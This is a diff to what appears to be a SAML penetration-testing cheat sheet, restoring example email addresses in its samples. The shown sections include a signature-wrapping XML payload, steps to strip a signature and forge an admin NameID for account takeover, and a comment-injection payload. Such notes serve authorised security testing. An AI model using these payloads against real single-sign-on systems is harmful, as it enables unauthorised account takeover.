@@ -42,14 +42,14 @@ Entry points:
 
 ### Attack 1: XSW - Signature Wrapping
 ```xml
-<!-- Original: legit assertion by <EMAIL-REDACTED> -->
-<!-- Modified: inject evil assertion with <EMAIL-REDACTED> before the signed one -->
+<!-- Original: legit assertion by user@company.com -->
+<!-- Modified: inject evil assertion with admin@company.com before the signed one -->
 <saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>  <!-- Attacker-controlled -->
+    <NameID>admin@company.com</NameID>  <!-- Attacker-controlled -->
   </saml:Assertion>
   <saml:Assertion ID="legit">
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>user@company.com</NameID>
     <ds:Signature><!-- Valid, covers ID=legit --></ds:Signature>
   </saml:Assertion>
 </saml:Response>
@@ -61,7 +61,7 @@ Use SAMLRaider Burp extension for automated XSW1-XSW8 testing.
 # 1. Decode
 echo "BASE64_SAML" | base64 -d | xmllint --format - > saml.xml
 # 2. Delete entire <Signature> element
-# 3. Change NameID to <EMAIL-REDACTED>
+# 3. Change NameID to admin@company.com
 # 4. Re-encode
 base64 -w0 saml.xml
 # 5. POST -- if server doesn't verify signature = Critical ATO
@@ -70,7 +70,7 @@ base64 -w0 saml.xml
 ### Attack 3: Comment Injection
 ```xml
 <NameID>admin<!---->@company.com</NameID>
-<!-- Signature covers "admin<!---->@company.com" but parser sees "<EMAIL-REDACTED>" -->
+<!-- Signature covers "admin<!---->@company.com" but parser sees "admin@company.com" -->
 ```
 
 ### Attack 4: XXE in SAML Assertion
